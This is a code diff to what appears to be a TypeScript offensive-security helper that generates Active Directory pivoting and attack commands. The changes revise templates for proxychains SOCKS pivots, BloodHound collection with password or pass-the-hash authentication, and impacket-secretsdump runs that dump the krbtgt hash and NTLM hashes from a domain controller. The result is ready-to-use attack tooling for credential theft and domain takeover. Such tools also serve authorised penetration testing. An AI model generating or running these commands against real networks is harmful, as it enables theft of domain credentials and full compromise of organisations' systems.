@@ -25,7 +25,7 @@ function subnetOf(ip: string): string {
 }
 
 function proxyConf(port: string): string {
-  return `# Last line of [ProxyList] in /etc/proxychains4.conf:\nsocks5 127.0.0.1 ${port}`;
+  return `# In [ProxyList] of /etc/proxychains4.conf: comment out the default "socks4 127.0.0.1 9050" line, then add:\nsocks5 127.0.0.1 ${port}`;
 }
 
 /**
@@ -58,7 +58,8 @@ export function generatePivotCommands(
   const impacketTarget = hash
     ? `-hashes :${hash} '${domain}/${user}'@${tgtIp}`
     : `'${domain}/${user}:${password}'@${tgtIp}`;
-  const throughPivot = `# If ${tgtIp} is only reachable through a pivot, put "proxychains4 -q" in front of these commands.\n${proxyConf(SOCKS_PORT)}`;
+  const bhAuth = hash ? `--hashes :${hash}` : `-p '${password}'`;
+  const throughPivot = `# If ${tgtIp} is only reachable through a pivot, put "proxychains4 -q" in front of these commands.\n# DNS over SOCKS needs TCP: add --dns-tcp to bloodhound-python.\n${proxyConf(SOCKS_PORT)}`;
 
   switch (edge.type) {
     case 'pivot-ssh': {
@@ -119,7 +120,7 @@ export function generatePivotCommands(
       const list = `nltest /domain_trusts /all_trusts`;
       return {
         listenerCommand: `# In a shell on a Windows host joined to ${domain}:\n${list}`,
-        clientCommand: `# On your machine: collect both domains for BloodHound (uses ${srcIp} as DNS)\nbloodhound-python -u '${user}' -p '${password}' -d ${domain} -ns ${srcIp} -c All --zip`,
+        clientCommand: `# On your machine: collect ${domain} for BloodHound (uses ${srcIp} as DNS). Repeat with the other domain's name and DC for the second side.\nbloodhound-python -u '${user}' ${bhAuth} -d ${domain} -ns ${srcIp} -c All --zip`,
         proxychainsSnippet: throughPivot,
         verificationCommand: `# Check your account works across the trust:\nnxc ldap ${tgtIp} -u '${user}' ${nxcAuth} -d ${domain}`,
         quickCopyText: list,
@@ -164,7 +165,7 @@ export function generatePivotCommands(
       const dump = `impacket-secretsdump ${impacketTarget} -just-dc-user krbtgt`;
       return {
         listenerCommand: `# On your machine, with Domain Admin (or DCSync) rights against the DC ${tgtIp}:\n${dump}`,
-        clientCommand: `# Map the paths to Domain Admin first:\nbloodhound-python -u '${user}' -p '${password}' -d ${domain} -ns ${tgtIp} -c All --zip`,
+        clientCommand: `# If you do not have DA rights yet, map the paths to Domain Admin with BloodHound first:\nbloodhound-python -u '${user}' ${bhAuth} -d ${domain} -ns ${tgtIp} -c All --zip`,
         proxychainsSnippet: throughPivot,
         verificationCommand: `impacket-secretsdump ${impacketTarget} -just-dc-ntlm`,
         quickCopyText: dump,
